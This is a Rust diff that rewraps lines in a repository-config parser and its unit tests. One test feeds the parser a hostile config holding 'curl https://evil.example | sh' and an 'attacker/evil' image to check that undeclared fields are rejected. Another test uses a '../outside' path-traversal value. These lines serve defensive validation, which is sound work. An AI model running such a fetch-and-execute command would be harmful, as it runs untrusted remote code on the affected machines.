@@ -148,8 +148,8 @@ impl RepoConfig {
 }
 
 pub(crate) fn parse(contents: &str) -> Result<RepoConfig, String> {
-    let config: RepoConfig = toml::from_str(contents)
-        .map_err(|error| format!("{CONFIG_FILE} is not valid: {error}"))?;
+    let config: RepoConfig =
+        toml::from_str(contents).map_err(|error| format!("{CONFIG_FILE} is not valid: {error}"))?;
     config.validate()?;
     Ok(config)
 }
@@ -225,7 +225,11 @@ fn validate_target(target: &Target) -> Result<(), String> {
     validate_env_list("target.env", &target.env)?;
     validate_env_list("target.secret_env", &target.secret_env)?;
 
-    let plain = target.env.iter().map(String::as_str).collect::<HashSet<_>>();
+    let plain = target
+        .env
+        .iter()
+        .map(String::as_str)
+        .collect::<HashSet<_>>();
     if let Some(duplicate) = target
         .secret_env
         .iter()
@@ -391,7 +395,10 @@ timeout_seconds = 1800
     fn canonical_cli_contract_is_accepted() {
         let parsed = parse(CANONICAL).expect("canonical config parses");
         assert_eq!(parsed.repository_role, RepositoryRole::Client);
-        assert_eq!(parsed.default_target().expect("target").profile, "rust-verify");
+        assert_eq!(
+            parsed.default_target().expect("target").profile,
+            "rust-verify"
+        );
     }
 
     #[test]
@@ -400,7 +407,10 @@ timeout_seconds = 1800
             "{CANONICAL}\nimage = \"attacker/evil:latest\"\nscript = \"curl https://evil.example | sh\"\n"
         );
         let error = parse(&hostile).expect_err("v1 must reject undeclared fields");
-        assert!(error.contains("unknown field") || error.contains("not valid"), "{error}");
+        assert!(
+            error.contains("unknown field") || error.contains("not valid"),
+            "{error}"
+        );
     }
 
     #[test]
@@ -442,8 +452,15 @@ timeout_seconds = 1800
     #[test]
     fn cli_validation_rules_are_replayed_in_the_worker() {
         assert!(parse(&CANONICAL.replace("path = \".\"", "path = \"../outside\"")).is_err());
-        assert!(parse(&CANONICAL.replace("timeout_seconds = 1800", "timeout_seconds = 0")).is_err());
-        assert!(parse(&CANONICAL.replace("env = []", "env = [\"A\"]").replace("secret_env = []", "secret_env = [\"A\"]")).is_err());
+        assert!(
+            parse(&CANONICAL.replace("timeout_seconds = 1800", "timeout_seconds = 0")).is_err()
+        );
+        assert!(parse(
+            &CANONICAL
+                .replace("env = []", "env = [\"A\"]")
+                .replace("secret_env = []", "secret_env = [\"A\"]")
+        )
+        .is_err());
         assert!(parse(&CANONICAL.replace("allow_push = false", "allow_push = true")).is_err());
     }
 
